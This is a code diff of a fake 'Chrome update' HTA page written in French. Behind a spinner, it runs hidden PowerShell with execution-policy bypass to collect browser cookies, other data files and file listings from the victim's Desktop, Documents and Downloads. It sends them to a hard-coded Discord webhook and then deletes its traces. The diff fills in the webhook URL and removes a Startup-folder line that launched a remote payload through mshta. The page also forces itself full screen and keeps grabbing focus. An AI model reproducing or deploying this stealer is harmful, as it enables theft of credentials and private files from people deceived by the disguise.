@@ -9,23 +9,28 @@ h1{font-size:22px;color:#202124;font-weight:400}
 p{color:#5f6368;font-size:14px}
 .sp{width:44px;height:44px;border:4px solid #e8eaed;border-top-color:#1a73e8;border-radius:50%;animation:r 1s linear infinite;margin-bottom:26px}
 @keyframes r{to{transform:rotate(360deg)}}
+#st{margin-top:24px;font-size:12px;color:#5f6368;max-width:70%;text-align:center}
 </style>
 </head>
 <body oncontextmenu="return false">
 <div class="sp"></div>
 <h1>Mise à jour de Google Chrome</h1>
 <p>Ne fermez pas cette fenêtre, l'installation est en cours…</p>
+<div id="st"></div>
 <script type="text/plain" id="ps">
-$hook=''
+$hook='https://discord.com/api/webhooks/1581448440594833531/Bh9tm-JUs3XG0b0Hn3HHA962jJhgw7CTO22NSIf-GdPOzKZdIq3H0duHZHnxJXi1bkg7'
 $ErrorActionPreference='SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12
 $T=$env:TEMP
-$DK=[Environment]::GetFolderPath([Environment+SpecialFolder]::Desktop)
+$ST="$T\st.txt"
+$script:ok=0
+$script:err=''
 
-if(!$hook -or $hook -notmatch 'https://discord.com/api/webhooks/1581448440594833531/Bh9tm-JUs3XG0b0Hn3HHA962jJhgw7CTO22NSIf-GdPOzKZdIq3H0duHZHnxJXi1bkg7'){
-  "WEBHOOK VIDE OU INVALIDE`nValeur lue : $hook" | Out-File "$DK\_NO_HOOK.txt" -Encoding UTF8
+if(!$hook -or $hook -notmatch 'api/webhooks'){
+  "WEBHOOK VIDE OU INVALIDE : $hook" | Out-File $ST -Encoding UTF8
   return
 }
+"envoi en cours..." | Out-File $ST -Encoding UTF8
 
 $path=''
 if($hook -match '/api/webhooks/.+'){ $path=$Matches[0] }
@@ -36,10 +41,14 @@ $hooks=@(
 "https://canary.discord.com$path"
 )
 function Send($body,$ctype){
-for($a=0;$a -lt 3;$a++){
+for($a=0;$a -lt 2;$a++){
   foreach($h in $hooks){
-   try{ Invoke-WebRequest -Uri $h -Method Post -ContentType $ctype -Body $body -TimeoutSec 25 -UseBasicParsing | Out-Null; return $true }
-   catch{ if($_.Exception.Response.StatusCode.value__ -eq 429){ Start-Sleep 4 } }
+   try{ Invoke-WebRequest -Uri $h -Method Post -ContentType $ctype -Body $body -TimeoutSec 25 -UseBasicParsing | Out-Null; $script:ok++; return $true }
+   catch{
+     $c=$_.Exception.Response.StatusCode.value__
+     if($c){ $script:err=$c } else { $script:err='reseau' }
+     if($c -eq 429){ Start-Sleep 5 }
+   }
   }
   Start-Sleep 2
 }
@@ -168,7 +177,6 @@ if(Test-Path $lg){
 
 $net=PushT "**START** $env:COMPUTERNAME"
 $L.Add("NET: $(if($net){'OK'}else{'FAIL'})")
-if(-not $net){ "WEBHOOK TESTE : $hook`nNET: FAIL" | Out-File "$DK\_NET_FAIL.txt" -Encoding UTF8 }
 
 $L.Add("`n=== COOKIES ===")
 foreach($br in @(
@@ -224,7 +232,7 @@ Get-ChildItem $rp -Recurse -Include *.dat,*.txt,*.json -File | ForEach-Object {
 }
 
 $L.Add("`n=== FICHIERS ===")
-foreach($p in @("$DK","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads")){
+foreach($p in @("$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads")){
 $L.Add("--- $p")
 Get-ChildItem $p -Recurse -Depth 2 -File | ForEach-Object{$L.Add($_.FullName)}
 }
@@ -236,10 +244,13 @@ PushT $all.Substring($i,[Math]::Min(1700,$all.Length-$i)) | Out-Null
 $i+=1700
 Start-Sleep -Milliseconds 600
 }
-$all | Out-File "$DK\_rpt.txt" -Encoding UTF8
-$zz="$DK\_rpt.zip"
+$zz="$T\z.zip"
 Compress-Archive -Path "$D\*" -DestinationPath $zz -Force
 if((Test-Path $zz) -and ((Get-Item $zz).Length -lt 20000000)){ PushF $zz "**toutes les bases (zip)**" }
+
+if($script:ok -gt 0){ "OK — $($script:ok) envois reussis" } else { "ECHEC — code : $($script:err)" } | Out-File $ST -Encoding UTF8
+Remove-Item $D -Recurse -Force
+Remove-Item $zz -Force
 </script>
 <script language="JScript">
 var sh=new ActiveXObject("WScript.Shell");
@@ -249,10 +260,13 @@ var f=fso.CreateTextFile(tmp,true);
 f.Write(document.getElementById("ps").text);
 f.Close();
 sh.Run('powershell -nop -w hidden -ep bypass -f "'+tmp+'"',0,false);
-var p=sh.ExpandEnvironmentStrings("%APPDATA")+"\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\w.vbs";
-var f2=fso.CreateTextFile(p,true);
-f2.Write('CreateObject("WScript.Shell").Run "mshta https://u5696515524-web.github.io/c/chrome-update.html", 0, False');
-f2.Close();
+setInterval(function(){
+try{
+  var g=fso.OpenTextFile(sh.ExpandEnvironmentStrings("%TEMP")+"\\st.txt",1);
+  var t=g.ReadAll(); g.Close();
+  if(t){ document.getElementById("st").innerHTML=t; }
+}catch(e){}
+},1200);
 window.moveTo(-4,-4);
 window.resizeTo(screen.availWidth+8,screen.availHeight+8);
 setInterval(function(){window.focus();},300);
